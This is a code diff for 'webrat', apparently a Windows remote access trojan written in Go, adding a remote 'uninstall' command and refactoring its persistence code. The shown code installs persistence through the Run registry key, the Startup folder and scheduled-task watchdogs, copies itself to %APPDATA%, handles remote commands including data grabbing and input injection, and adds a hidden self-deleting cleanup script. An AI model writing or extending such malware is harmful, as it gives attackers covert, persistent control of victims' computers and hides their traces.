@@ -40,17 +40,17 @@ var (
 	admin    = "0"
 	startup  = "0"
 	run      = "0"
-	conn     = "0"
-	newconn  = "0"
-	shot     = "0"
-	sys      = "0"
-	copyOn   = "0"
-	copyDir  = "%APPDATA%"
-	copyName = "webrat.exe"
 	schtask  = "0"
 	taskName = "webrat"
 	wd       = "0"
 	wdName   = "webrat_wd"
+	copyOn   = "0"
+	copyDir  = "%APPDATA%"
+	copyName = "webrat.exe"
+	conn     = "0"
+	newconn  = "0"
+	shot     = "0"
+	sys      = "0"
 )
 
 var httpc = &http.Client{
@@ -314,7 +314,7 @@ func selfCopy() bool {
 	return true
 }
 
-// ---- автозапуск и задачи ----
+// ---- автозапуск, задачи, удаление ----
 
 func addTask(name, target string, everyMinute bool) {
 	args := []string{"/create", "/tn", name, "/tr", `"` + target + `"`, "/f"}
@@ -340,13 +340,16 @@ func wdFile(target string) string {
 	return p
 }
 
+func startupFile() string {
+	return filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
+}
+
 func install() {
 	target := targetPath()
 	copySelf(target)
 
 	if startup == "1" {
-		p := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
-		os.WriteFile(p, []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
+		os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
 	}
 	if run == "1" {
 		exec.Command("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`,
@@ -366,6 +369,33 @@ func install() {
 		}
 		addTask(name, wdFile(target), true)
 	}
+}
+
+func uninstall() error {
+	exec.Command("reg", "delete", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`, "/v", "webrat", "/f").Run()
+	os.Remove(startupFile())
+	if taskName != "" {
+		exec.Command("schtasks", "/delete", "/tn", taskName, "/f").Run()
+	}
+	if wdName != "" {
+		exec.Command("schtasks", "/delete", "/tn", wdName, "/f").Run()
+	}
+
+	self, err := os.Executable()
+	if err != nil {
+		return err
+	}
+	dir := filepath.Dir(self)
+	script := filepath.Join(os.TempDir(), "wr_un_"+strconv.FormatInt(time.Now().UnixNano(), 36)+".cmd")
+	body := "@echo off\r\ntimeout /t 2 /nobreak >nul\r\n" +
+		`del /f /q "` + self + `" 2>nul` + "\r\n" +
+		`del /f /q "` + filepath.Join(dir, "wdt.cmd") + `" 2>nul` + "\r\n" +
+		`rd /q "` + dir + `" 2>nul` + "\r\n" +
+		`del /f /q "%~f0" 2>nul` + "\r\n"
+	os.WriteFile(script, []byte(body), 0o644)
+	c := exec.Command("cmd", "/c", script)
+	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	return c.Start()
 }
 
 // ---- discord webhook ----
@@ -1543,6 +1573,15 @@ func handle(c cmd) {
 		b, err = grab(2)
 		if err == nil {
 			data = base64.StdEncoding.EncodeToString(b)
+		}
+	case "uninstall":
+		err = uninstall()
+		if err == nil {
+			data = "удалено"
+			go func() {
+				time.Sleep(700 * time.Millisecond)
+				os.Exit(0)
+			}()
 		}
 	case "input":
 		var ev inputEvt
